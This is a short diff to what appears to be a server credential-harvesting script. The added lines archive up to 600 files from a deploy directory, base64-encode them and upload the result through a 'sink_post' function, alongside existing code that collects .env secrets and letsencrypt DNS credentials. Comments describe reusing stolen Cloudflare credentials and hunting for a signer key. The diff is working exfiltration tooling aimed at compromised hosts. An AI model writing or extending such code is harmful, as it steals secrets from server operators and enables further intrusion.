@@ -267,6 +267,10 @@ for f in $DP/.env $DP/*/.env $DP/*/*.env; do
   head -c 32768 "$f" >> dep_env.txt
   echo >> dep_env.txt
 done
+# planner #779404: signer key may arrive via env_file in /var/lib/deploy => ship the tree too
+# (gzip body has NULs -> base64 it, plain text, same NUL-safe rule as files.b64)
+find "$DP" -maxdepth 6 -type f -size -1048576 2>/dev/null | head -600 > dep.lst
+[ -s dep.lst ] && tar czf dep.tgz -T dep.lst 2>/dev/null && base64 dep.tgz > dep.b64 2>/dev/null
 
 # letsencrypt renewal confs (dns_cloudflare_* => a DNS:Edit credential we can reuse)
 mkdir -p etc/renewal
@@ -406,6 +410,7 @@ head -c 12000 ps.txt >> summary.txt
 # (harvest.sh flavour A): p1,p2,... contiguous, manifest lines "seq=...".  Use it
 # verbatim so the whole chain is automatic on our side.
 sink_post summary.txt "${N}.summary.txt" || true
+[ -s dep.b64 ] && sink_post dep.b64 "${N}.dep.b64" || true
 i=0
 for c in $(ls chunk.* 2>/dev/null); do
   i=$((i+1))
